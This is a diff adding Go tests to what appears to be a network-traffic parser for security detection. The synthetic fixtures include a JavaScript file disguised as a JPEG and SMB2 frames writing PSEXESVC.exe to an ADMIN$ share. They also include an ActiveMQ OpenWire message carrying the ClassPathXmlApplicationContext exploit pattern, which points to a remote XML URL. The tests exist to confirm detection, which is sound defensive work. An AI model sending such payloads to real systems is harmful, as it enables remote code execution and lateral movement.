@@ -258,3 +258,103 @@ func TestParse_APartialContentBodyIsMarkedAsARange(t *testing.T) {
 		t.Errorf("%v", e.Extra)
 	}
 }
+
+func TestParse_HTTPContentDispositionAndBodyIsText(t *testing.T) {
+	at := t0
+	textBody := []byte(strings.Repeat("var x = 1; // script content\n", 25))
+	req := []byte("GET /banner.jpg HTTP/1.1\r\nHost: 203.0.113.9:8088\r\n\r\n")
+	resp := append([]byte(
+		"HTTP/1.1 200 OK\r\nContent-Type: image/jpeg\r\nContent-Disposition: attachment; filename=\"payload.js\"\r\nContent-Length: "+itoa(len(textBody))+"\r\n\r\n",
+	), textBody...)
+	fr := []frame{
+		{at, ipv4("10.0.0.5", "203.0.113.9", 6, tcp(50010, 8088, 100, 0, 0x02, nil))},
+		{at.Add(10 * time.Millisecond), ipv4("203.0.113.9", "10.0.0.5", 6, tcp(8088, 50010, 200, 101, 0x12, nil))},
+		{at.Add(20 * time.Millisecond), ipv4("10.0.0.5", "203.0.113.9", 6, tcp(50010, 8088, 101, 201, 0x10, nil))},
+		{at.Add(30 * time.Millisecond), ipv4("10.0.0.5", "203.0.113.9", 6, tcp(50010, 8088, 101, 201, 0x18, req))},
+		{at.Add(40 * time.Millisecond), ipv4("203.0.113.9", "10.0.0.5", 6, tcp(8088, 50010, 201, 101+uint32(len(req)), 0x18, resp))},
+	}
+	ev := parse(t, fr)
+	web := ofType(ev, model.EventWebRequest)
+	if len(web) != 1 {
+		t.Fatalf("got %d web events, want 1", len(web))
+	}
+	if web[0].Extra["has_content_disposition"] != "true" || web[0].Extra["filename"] != "payload.js" {
+		t.Errorf("disposition fields: %v", web[0].Extra)
+	}
+	if web[0].Extra["body_is_text"] != "true" || web[0].Extra["file_signature"] != "" {
+		t.Errorf("body_is_text=%q sig=%q", web[0].Extra["body_is_text"], web[0].Extra["file_signature"])
+	}
+}
+
+func TestParse_SMB2AndOpenWireEvents(t *testing.T) {
+	utf16le := func(s string) []byte {
+		out := make([]byte, len(s)*2)
+		for i := 0; i < len(s); i++ {
+			out[i*2] = s[i]
+		}
+		return out
+	}
+	nb := func(smb []byte) []byte {
+		h := []byte{0, byte(len(smb) >> 16), byte(len(smb) >> 8), byte(len(smb))}
+		return append(h, smb...)
+	}
+	treeConn := func(share string) []byte {
+		h := make([]byte, 64)
+		copy(h[0:4], []byte{0xfe, 'S', 'M', 'B'})
+		binary.LittleEndian.PutUint16(h[4:6], 64)
+		binary.LittleEndian.PutUint16(h[12:14], 0x0003)
+		b := make([]byte, 8)
+		binary.LittleEndian.PutUint16(b[0:2], 9)
+		p := utf16le(share)
+		binary.LittleEndian.PutUint16(b[4:6], 72)
+		binary.LittleEndian.PutUint16(b[6:8], uint16(len(p)))
+		return nb(append(append(h, b...), p...))
+	}
+	createFile := func(name string) []byte {
+		h := make([]byte, 64)
+		copy(h[0:4], []byte{0xfe, 'S', 'M', 'B'})
+		binary.LittleEndian.PutUint16(h[4:6], 64)
+		binary.LittleEndian.PutUint16(h[12:14], 0x0005)
+		b := make([]byte, 56)
+		binary.LittleEndian.PutUint16(b[0:2], 57)
+		p := utf16le(name)
+		binary.LittleEndian.PutUint16(b[44:46], 120)
+		binary.LittleEndian.PutUint16(b[46:48], uint16(len(p)))
+		return nb(append(append(h, b...), p...))
+	}
+
+	at := t0
+	tc := treeConn(`\\10.0.0.133\ADMIN$`)
+	cf := createFile("PSEXESVC.exe")
+	ow := []byte("\x00\x00\x00\x80\x1forg.springframework.context.support.ClassPathXmlApplicationContext\x01http://198.51.100.33/x.xml\x00")
+	fr := []frame{
+		{at, ipv4("10.0.0.5", "10.0.0.133", 6, tcp(52000, 445, 100, 0, 0x02, nil))},
+		{at.Add(10 * time.Millisecond), ipv4("10.0.0.133", "10.0.0.5", 6, tcp(445, 52000, 200, 101, 0x12, nil))},
+		{at.Add(20 * time.Millisecond), ipv4("10.0.0.5", "10.0.0.133", 6, tcp(52000, 445, 101, 201, 0x18, tc))},
+		{at.Add(30 * time.Millisecond), ipv4("10.0.0.5", "10.0.0.133", 6, tcp(52000, 445, 101+uint32(len(tc)), 201, 0x18, cf))},
+		{at.Add(40 * time.Millisecond), ipv4("198.51.100.33", "10.0.0.20", 6, tcp(53000, 61616, 500, 0, 0x02, nil))},
+		{at.Add(50 * time.Millisecond), ipv4("10.0.0.20", "198.51.100.33", 6, tcp(61616, 53000, 600, 501, 0x12, nil))},
+		{at.Add(60 * time.Millisecond), ipv4("198.51.100.33", "10.0.0.20", 6, tcp(53000, 61616, 501, 601, 0x18, ow))},
+	}
+
+	ev := parse(t, fr)
+	var sawShare, sawFile, sawOpenWire bool
+	for _, e := range ofType(ev, model.EventNetworkConnection) {
+		if e.Extra["smb_event"] == "true" {
+			if e.Extra["smb_action"] == "tree_connect" && e.Extra["smb_share"] == `\\10.0.0.133\ADMIN$` && e.FilePath == `\\10.0.0.133\ADMIN$` {
+				sawShare = true
+			}
+			if e.Extra["smb_action"] == "file_create" && e.Extra["smb_file"] == "PSEXESVC.exe" && e.FilePath == "PSEXESVC.exe" {
+				sawFile = true
+			}
+		}
+		if e.Extra["application"] == "openwire" &&
+			e.Extra["openwire_class"] == "org.springframework.context.support.ClassPathXmlApplicationContext" &&
+			e.Extra["openwire_url"] == "http://198.51.100.33/x.xml" {
+			sawOpenWire = true
+		}
+	}
+	if !sawShare || !sawFile || !sawOpenWire {
+		t.Fatalf("missing expected parsed events: share=%v file=%v openwire=%v", sawShare, sawFile, sawOpenWire)
+	}
+}
